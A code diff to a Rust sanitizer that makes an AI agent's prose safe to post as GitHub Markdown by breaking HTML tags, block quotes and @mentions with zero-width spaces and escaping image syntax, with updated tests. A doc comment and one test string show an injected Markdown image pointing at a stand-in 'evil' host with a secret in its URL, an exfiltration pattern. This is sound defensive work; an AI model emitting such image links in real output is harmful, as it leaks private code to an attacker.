@@ -446,7 +446,8 @@ fn strip_control(text: &str) -> String {
 
 /// Makes agent prose safe to publish as GitHub Markdown.
 ///
-/// - Escapes HTML, so no raw tags or comments reach the page.
+/// - Breaks HTML tags, comments, and block quotes with a zero-width space.
+///   Entities would show as `&lt;` inside code.
 /// - Disables Markdown images. GitHub fetches image URLs, so an injected
 ///   image could leak private code to an attacker server in the URL.
 /// - Breaks `@mentions` so the bot cannot ping users or teams.
@@ -454,14 +455,23 @@ pub fn sanitize_text(text: &str) -> String {
     let text = strip_control(text);
     let mut out = String::with_capacity(text.len());
     let mut prev: Option<char> = None;
-    for c in text.chars() {
+    let mut line_start = true;
+    let mut chars = text.chars().peekable();
+    while let Some(c) = chars.next() {
         match c {
-            '<' => out.push_str("&lt;"),
-            '>' => out.push_str("&gt;"),
+            '<' if chars
+                .peek()
+                .is_none_or(|n| n.is_ascii_alphabetic() || "/!?".contains(*n)) =>
+            {
+                out.push_str("<\u{200B}")
+            }
+            '>' if line_start => out.push_str("\u{200B}>"),
             '[' if prev == Some('!') => out.push_str("\\["),
             '@' if !prev.is_some_and(|p| p.is_alphanumeric()) => out.push_str("@\u{200B}"),
             _ => out.push(c),
         }
+        line_start = c == '\n'
+            || line_start && (c.is_whitespace() || c.is_ascii_digit() || "-*+.)>".contains(c));
         prev = Some(c);
     }
     out
@@ -696,7 +706,7 @@ mod tests {
         );
         let body = &out.findings[0].body;
         assert!(body.contains("95/100"));
-        assert!(body.contains("@\u{200B}team &lt;img&gt; !\\[x]"));
+        assert!(body.contains("@\u{200B}team <\u{200B}img> !\\[x]"));
         for value in [
             None,
             Some(Confidence {
@@ -766,7 +776,7 @@ mod tests {
             out.summary
                 .contains("#### Checks not run (agent report)\n\n- Unit tests: not run.")
         );
-        assert!(out.summary.contains("@\u{200B}team &lt;img&gt; !\\[x]"));
+        assert!(out.summary.contains("@\u{200B}team <\u{200B}img> !\\[x]"));
         assert!(!out.summary.contains("tests passed"));
         let long_check = format!(
             "Test-code inspection: {} complete.",
@@ -810,9 +820,25 @@ mod tests {
             sanitize_text("hi @team ![x](https://evil/?d=secret) <img src=x> a@b.c\u{1b}[31m");
         assert!(out.contains("@\u{200B}team"));
         assert!(out.contains("!\\[x]"));
-        assert!(out.contains("&lt;img"));
+        assert!(out.contains("<\u{200B}img"));
         assert!(out.contains("a@b.c"));
         assert!(!out.contains('\u{1b}'));
+        for tag in ["<a", "</a", "<!--", "<?x", "x <", "[a](x`)<img src=y>`"] {
+            let out = sanitize_text(tag);
+            assert!(out.contains("<\u{200B}"), "{out}");
+        }
+    }
+
+    #[test]
+    fn sanitized_code_shows_no_entities() {
+        assert_eq!(
+            sanitize_text("`<slug> apply` if a < b && c -> d"),
+            "`<\u{200B}slug> apply` if a < b && c -> d"
+        );
+        assert_eq!(
+            sanitize_text("> a\n - > b\n1. > c > d"),
+            "\u{200B}> a\n - \u{200B}> b\n1. \u{200B}> c > d"
+        );
     }
 
     #[test]
